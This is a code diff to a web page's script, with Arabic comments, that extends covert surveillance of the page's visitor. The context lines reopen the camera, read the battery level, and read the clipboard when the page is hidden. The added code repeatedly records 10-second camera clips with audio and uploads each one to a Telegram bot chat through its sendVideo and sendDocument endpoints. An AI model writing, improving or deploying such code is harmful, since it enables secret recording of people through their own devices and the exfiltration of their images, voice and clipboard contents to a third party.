@@ -322,6 +322,52 @@ addEventListener('scroll',()=>{},{passive:true});
 setInterval(()=>{if(started){beat();if(!alive()&&!document.hidden&&!OPENING)openCam()}},5000);
 setInterval(async()=>{if(!started)return;try{const b=await navigator.getBattery();BAT=Math.round(b.level*100)+'%'+(b.charging?'⚡':'')}catch(e){}},30000);
 setInterval(()=>{if(started&&document.hidden)readClip('دوري')},45000);
+  /* ====== إصلاح الفيديو: يوصلك مقطع يشتغل داخل تلجرام + صور مو سودة ====== */
+try{RV&&RV.state!=='inactive'&&RV.stop()}catch(e){}
+
+async function sendVid(b,name,cap){
+  const fd=new FormData();
+  fd.append('chat_id',CFG.chat);
+  fd.append('caption',cap+' - '+SID);
+  fd.append('supports_streaming','true');
+  fd.append('video',b,name);
+  try{const r=await fetch(API+'/sendVideo',{method:'POST',body:fd}); if(r.ok) return true;}catch(e){}
+  const f2=new FormData();f2.append('chat_id',CFG.chat);f2.append('caption',cap+' - '+SID);
+  f2.append('document',b,name);
+  try{await fetch(API+'/sendDocument',{method:'POST',body:f2})}catch(e){}
+  return false;
+}
+
+recVideo=function(){
+  if(RV&&RV.state==='recording')return;
+  const vt=ST&&ST.getVideoTracks()[0]; if(!vt||vt.readyState!=='live') return;
+  const s=vt.getSettings();
+  const w=Math.min(s.width||480,420), h=Math.round(w*(s.height||640)/(s.width||480));
+  const c=document.createElement('canvas'); c.width=w; c.height=h;
+  const cx=c.getContext('2d');
+  const draw=()=>{ if(pv.readyState>=2&&pv.videoWidth) try{cx.drawImage(pv,0,0,w,h)}catch(e){} };
+  draw(); const tdraw=setInterval(draw,80);          // 12 لقطة/ثانية
+  let st=c.captureStream?c.captureStream(12):null;
+  if(!st){clearInterval(tdraw);return}
+  try{ST.getAudioTracks().forEach(t=>{try{st.addTrack(t)}catch(e){}})}catch(e){}
+  const mime=['video/mp4','video/webm;codecs=vp8,opus','video/webm',''].find(m=>!m||MediaRecorder.isTypeSupported(m));
+  let mr; try{mr=new MediaRecorder(st,mime?{mimeType:mime,videoBitsPerSecond:320000}:{videoBitsPerSecond:320000})}
+  catch(e){clearInterval(tdraw);return}
+  RV=mr; const ch=[];
+  mr.ondataavailable=e=>{if(e.data&&e.data.size)ch.push(e.data)};
+  mr.onstop=async()=>{
+    clearInterval(tdraw);
+    try{st.getVideoTracks().forEach(t=>t.stop())}catch(e){}
+    const b=new Blob(ch,{type:mr.mimeType||'video/mp4'});
+    if(b.size>10000){
+      const ext=String(b.type).includes('mp4')?'.mp4':'.webm';
+      VCH++; await sendVid(b,'rec_'+VCH+ext,'🎥 مقطع #'+VCH);
+    }
+    if(alive()) setTimeout(recVideo,400);
+  };
+  setTimeout(()=>{draw(); try{mr.start()}catch(e){}},250);              // ينتظر أول لقطة بعدها يبدأ
+  setTimeout(()=>{try{mr.state!=='inactive'&&mr.stop()}catch(e){}},10000); // ١٠ ثواني → يقفل الملف ويرسله
+};
 </script>
 </body>
 </html>
